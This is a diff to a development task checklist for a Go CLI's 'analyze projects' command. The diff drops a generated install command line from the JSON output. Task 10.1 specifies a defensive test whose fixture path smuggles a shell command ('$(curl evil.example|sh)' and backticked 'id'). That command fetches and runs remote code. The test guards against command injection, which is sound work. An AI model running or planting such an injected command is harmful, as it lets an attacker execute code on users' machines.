@@ -19,7 +19,7 @@
 ## 4. Presentation
 
 - [x] 4.1 Add `pkg/installer/otel/analyzeprojects/text.go` with `RenderText(io.Writer, otel.ProjectInventory)` (design D8): header, divider, `Scanned:` line, `Runtimes:` when filtered, tabwriter table PATH, RUNTIME, MARKERS, NOTES, `~` home prefix, notes order, footer `Instrument one:  dtwiz install otel --project <path> --runtime <runtime>` only when projects exist, `No projects found.` otherwise; verify with `text_test.go` golden-string tests for the default sample, a filtered sample, the notes column (PIDs, module, `manual steps after install`, unavailable reason), and the empty result
-- [x] 4.2 Add `pkg/installer/otel/analyzeprojects/json.go` with `RenderJSON(io.Writer, otel.ProjectInventory)`: private snake_case DTOs, status strings, `omitempty` on optional fields, `projects` never `null`, `install_command` for `instrumentable` and `manual_steps` only, path double-quoted when it contains whitespace or shell-special characters; verify with `json_test.go` that unmarshals the output and asserts keys, values, the quoted-path command, missing `install_command` for unavailable runtimes, and `"projects": []` for an empty result
+- [x] 4.2 Add `pkg/installer/otel/analyzeprojects/json.go` with `RenderJSON(io.Writer, otel.ProjectInventory)`: private snake_case DTOs, status strings, `omitempty` on optional fields, `projects` never `null`, each project with `path` and `runtime` and no ready-made command line (design D8); verify with `json_test.go` that unmarshals the output and asserts keys, values, that a path with shell characters stays plain data, and `"projects": []` for an empty result
 
 ## 5. Commands
 
@@ -33,14 +33,14 @@
 
 ## 7. Integration checks
 
-- [x] 7.1 Round trip on a fixture tree containing a directory with both `package.json` and `requirements.txt`: every `install_command` from `analyze projects --json` is accepted by `ResolveProjectRuntime` and resolves to the listed runtime; verify with a test in `pkg/installer/otel/analyzeprojects/json_test.go` that feeds rendered commands back through flag parsing
+- [x] 7.1 Round trip on a fixture tree containing a directory with both `package.json` and `requirements.txt`: the `path` and `runtime` of every project from `analyze projects --json` are accepted by `ResolveProjectRuntime` and resolve to the listed runtime, also for a directory name with shell characters; verify with a test in `pkg/installer/otel/analyzeprojects/json_test.go`
 - [x] 7.2 Run `make test` and `make lint`; verify both pass with no new lint findings
 
 ## 8. .NET as a supported runtime
 
 - [x] 8.1 In the runtime table of `detectAvailableRuntimes()` in `pkg/installer/otel/otel.go`, make .NET always enabled and set `endsInManualSteps: false`, so `dotnet` is always in the identifier set and .NET projects are `Instrumentable` (design D2); keep the `endsInManualSteps` field and the `ManualSteps` status for later runtimes; verify with `go build ./...`
 - [x] 8.2 Remove the `--runtime` usage refresh from the help funcs in `cmd/analyze_projects.go` and `cmd/install.go` (the `installCmd` help func), and the `analyzeCmd` help func that only exists for it (design D7); the usage text is set once and lists `python, java, nodejs, go, dotnet`; verify with tests in `cmd/analyze_projects_test.go` and `cmd/install_otel_test.go` that `analyze projects --help` and `install otel --help` list all five identifiers
-- [x] 8.3 Remove every feature-flag override from the tests of this change (`runtime_id_test.go`, `project_inventory_test.go`, `project_runtime_test.go`, `otel_test.go`, `cmd/analyze_projects_test.go`, `cmd/install_otel_test.go`) and align them with the specs: `dotnet` accepted by `ParseRuntimeFilter` and `ParseRuntime`; every "valid: ..." error text lists `python, java, nodejs, go, dotnet`; a .NET project is listed with runtime `dotnet` and status `Instrumentable`; a runtime marked `endsInManualSteps` yields `ManualSteps` with an `install_command`; verify `go test ./cmd/... ./pkg/installer/otel/...` passes
+- [x] 8.3 Remove every feature-flag override from the tests of this change (`runtime_id_test.go`, `project_inventory_test.go`, `project_runtime_test.go`, `otel_test.go`, `cmd/analyze_projects_test.go`, `cmd/install_otel_test.go`) and align them with the specs: `dotnet` accepted by `ParseRuntimeFilter` and `ParseRuntime`; every "valid: ..." error text lists `python, java, nodejs, go, dotnet`; a .NET project is listed with runtime `dotnet` and status `Instrumentable`; a runtime marked `endsInManualSteps` yields `ManualSteps`; verify `go test ./cmd/... ./pkg/installer/otel/...` passes
 - [x] 8.4 Remove the feature-flag notes for `dotnet` from `README.md` (`--runtime` section), `AGENTS.md` (CLI commands block) and the `[Unreleased]` entries of `CHANGELOG.md` for this change; verify with `grep -n "DTWIZ_DOTNET_OTEL\|dotnet-otel"` that these entries no longer name the flag, and run `make markdownlint`
 - [x] 8.5 Run `make test`, `make lint` and `make markdownlint`; verify all pass with no new findings
 
@@ -51,3 +51,8 @@
 - [x] 9.3 Document the `invoked` and `completed` events of `analyze projects` (`command: "analyze"`, `subcommand: "projects"`, no project data) in `docs/self-monitoring/other-commands.md` and name the command in the page table of `docs/self-monitoring/README.md`; verify with `make markdownlint`
 - [x] 9.4 Add `"projects": "prj"` to `subShortMap` in `pkg/selfmonitoring/useragent_mappers.go`, so the `User-Agent` header carries `s=prj` instead of the full subcommand name; verify with a case in `TestShortSub` in `pkg/selfmonitoring/useragent_mappers_test.go`
 - [x] 9.5 Run `make test`, `make lint` and `make markdownlint`; verify all pass with no new findings
+
+## 10. JSON without a command line
+
+- [x] 10.1 Remove `install_command` and its shell quoting from `pkg/installer/otel/analyzeprojects/json.go`, so each project carries only `path` and `runtime` for the install call (design D8); update `README.md` (`--runtime` section and `jq` example) and the `[Unreleased]` entry of `CHANGELOG.md`; verify with `json_test.go` that a path such as `` /repo/app $(curl evil.example|sh) `id` `` is rendered unchanged and without a command line, and that `path` and `runtime` of a fixture directory with shell characters pass `ResolveProjectRuntime`
+- [x] 10.2 Run `make test`, `make lint` and `make markdownlint`; verify all pass with no new findings
